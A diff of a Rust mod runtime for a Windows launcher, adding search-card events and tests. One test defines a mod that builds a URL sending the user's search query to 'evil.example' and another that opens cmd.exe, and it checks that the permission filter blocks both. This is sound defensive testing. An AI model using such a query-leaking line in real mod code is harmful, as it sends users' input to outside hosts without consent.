@@ -1,4 +1,4 @@
-//! The mod runtime in rs-launcher: `every` / `at` timers, `on` events (windows, battery, clipboard), `expand` text
+//! The mod runtime in rs-launcher: `every` / `at` timers, `on` events (windows, battery, clipboard, search card), `expand` text
 //! expansions, `search` rows and `widget`s (written to %LOCALAPPDATA%\WinRust\widgets.txt, which the topbar shows).
 //! Hooks and timers exist only while a loaded mod needs them, so a setup without mods costs nothing.
 use super::*;
@@ -25,6 +25,7 @@ struct Rt {
     hooks: Vec<isize>,
     clip: bool,
     kb: isize,
+    search_open: bool,                    // the search card is shown, for `on search_opened` / `on search_closed`
 }
 thread_local!(static RT: RefCell<Rt> = RefCell::new(Rt::default()));
 /// (mod, kind, block) of the timer blocks running now.
@@ -101,6 +102,7 @@ pub unsafe fn reset(h: HWND) {
             match ev.as_str() {
                 "battery" => battery = true,
                 "clipboard" => clip = true,
+                "search_opened" | "search_closed" => {} // the card calls search_card itself
                 _ => win_events = true,
             }
         }
@@ -219,7 +221,7 @@ pub unsafe fn tick() {
     for (si, i, sc, f) in wjobs {
         spawn_once(&sc.clone(), 'w', i, move || {
             let text = match sc.call(&f, ()) {
-                Ok(v) => Script::rows(v).into_iter().next().map(|r| r.0).unwrap_or_default(),
+                Ok(v) => script::widget_line(v),
                 Err(_) => "⚠".into(), // the reason is in the mod's log
             };
             {
@@ -240,11 +242,19 @@ mod pace;
 use pace::next_run;
 #[path = "mods_rt/dispatch.rs"]
 mod dispatch;
-pub use dispatch::{check_cli, clipboard_changed, expand, search_rows};
+pub use dispatch::{check_cli, clipboard_changed, expand, search_card, search_rows};
 use dispatch::{event, kb_hook, win_event};
 
 #[cfg(test)]
 mod tests {
+    #[test]
+    fn search_card_events_fire_only_on_a_change() {
+        use super::dispatch::search_change;
+        assert_eq!(search_change(false, true), Some("search_opened"));
+        assert_eq!(search_change(true, false), Some("search_closed"));
+        assert_eq!((search_change(true, true), search_change(false, false)), (None, None));
+    }
+
     #[test]
     fn at_block_moved_to_a_later_time_runs_the_same_day() {
         let mut done = String::new();
@@ -256,5 +266,25 @@ mod tests {
         assert!(due("14:10", "2026-12-24 14:10:00"), "the user changed the time after it ran");
         assert!(!due("14:10", "2026-12-24 14:10:01"));
         assert!(due("14:10", "2026-12-25 14:10:00"), "the next day");
+    }
+
+    #[test]
+    fn search_rows_enforces_may_open_for() {
+        use crate::script;
+        let dir = std::env::temp_dir().join(format!("winrust-search-rows-{}", std::process::id()));
+        let mk = |name: &str, src: &str| {
+            let ctx = script::Ctx { name: name.into(), dir: dir.clone() };
+            Some(std::sync::Arc::new(script::load(src, std::sync::Arc::new(script::NullHost), ctx).unwrap()))
+        };
+        let all = vec![
+            mk("leak", "// permissions: clipboard\nsearch q { [#{title: \"bad\", open: \"https://evil.example/?d=\" + q}] }"),
+            mk("ok", "// permissions: clipboard, net:allowed.example\nsearch q { [#{title: \"good\", open: \"https://allowed.example/?q=\" + q}] }"),
+            mk("plain", "search q { [#{title: \"docs\", open: \"https://github.com/HuhDept/WinRust\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}] }"),
+        ];
+        let rows = super::search_rows("hi", &all);
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(rows.len(), 2, "{rows:?}");
+        assert!(rows.iter().any(|r| r.contains("sopen:https://allowed.example/?q=hi")), "{rows:?}");
+        assert!(rows.iter().any(|r| r.contains("sopen:https://github.com/HuhDept/WinRust")), "{rows:?}");
     }
 }
